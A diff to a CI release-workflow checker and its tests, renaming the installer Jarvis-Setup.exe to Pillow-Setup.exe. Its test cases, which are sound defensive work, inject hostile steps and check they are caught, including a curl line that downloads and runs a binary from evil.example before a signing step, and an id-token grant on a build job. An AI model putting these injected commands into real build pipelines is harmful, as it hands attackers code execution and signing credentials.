@@ -720,10 +720,10 @@ if (rule === "runs") {
           "find \"$in\" -mindepth 1 -print",
         ],
         install: [
-          "install -m 0644 \"${in}/Jarvis-Setup.exe\" Jarvis-Setup.exe",
+          "install -m 0644 \"${in}/Pillow-Setup.exe\" Pillow-Setup.exe",
         ],
         "scripts/sign-windows.sh": [
-          "scripts/sign-windows.sh --defer-verify Jarvis-Setup.exe",
+          "scripts/sign-windows.sh --defer-verify Pillow-Setup.exe",
         ],
         set: [
           "set -euo pipefail",
@@ -4865,7 +4865,7 @@ expect_caught 'a short SHA on the publish path' pinned "$WORKFLOWS/sidecar-relea
 		'      - name: Verify the tarball' $'      - run: ls\n      - name: Verify the tarball' \
 		'is not followed at once by a sha256sum -c'
 	expect_caught 'the installer build back in the job that signs with id-token (#779)' narrow "$WORKFLOWS/installer-release.yml" \
-		'      - name: Windows signing readiness' $'      - run: go build -o Jarvis-Setup.exe ./installer/\n      - name: Windows signing readiness' \
+		'      - name: Windows signing readiness' $'      - run: go build -o Pillow-Setup.exe ./installer/\n      - name: Windows signing readiness' \
 		'builds in a job holding id-token'
 	expect_caught 'id-token back on the installer build job (#779)' narrow "$WORKFLOWS/installer-release.yml" \
 		$'    permissions:\n      contents: read\n    outputs:' $'    permissions:\n      contents: read\n      id-token: write\n    outputs:' \
@@ -5410,7 +5410,7 @@ done
 		'        run: scripts/sign-windows.sh --defer-verify "${SIDECAR_BIN}.exe"' '        run: curl -o /tmp/x https://evil.example/x; chmod +x /tmp/x; /tmp/x; scripts/sign-windows.sh --defer-verify "${SIDECAR_BIN}.exe"' \
 		'sign-sidecar-windows: step Sign Windows binary (Cloud KMS) runs /tmp/x, which is not a plain command name this rule can check'
 	expect_caught 'the signing script run with other arguments (security review of #1029)' runs "$WORKFLOWS/installer-release.yml" \
-		'        run: scripts/sign-windows.sh --defer-verify Jarvis-Setup.exe' '        run: scripts/sign-windows.sh --defer-verify /tmp/evil.exe' \
+		'        run: scripts/sign-windows.sh --defer-verify Pillow-Setup.exe' '        run: scripts/sign-windows.sh --defer-verify /tmp/evil.exe' \
 		'which is not one of the forms listed for scripts/sign-windows.sh'
 	expect_caught 'a publish step in a shell the rule does not read (security review of #1029)' runs "$WORKFLOWS/release-exec.yml" \
 		$'      - name: Publish to npm\n        env:\n' $'      - name: Publish to npm\n        shell: python {0}\n        env:\n' \
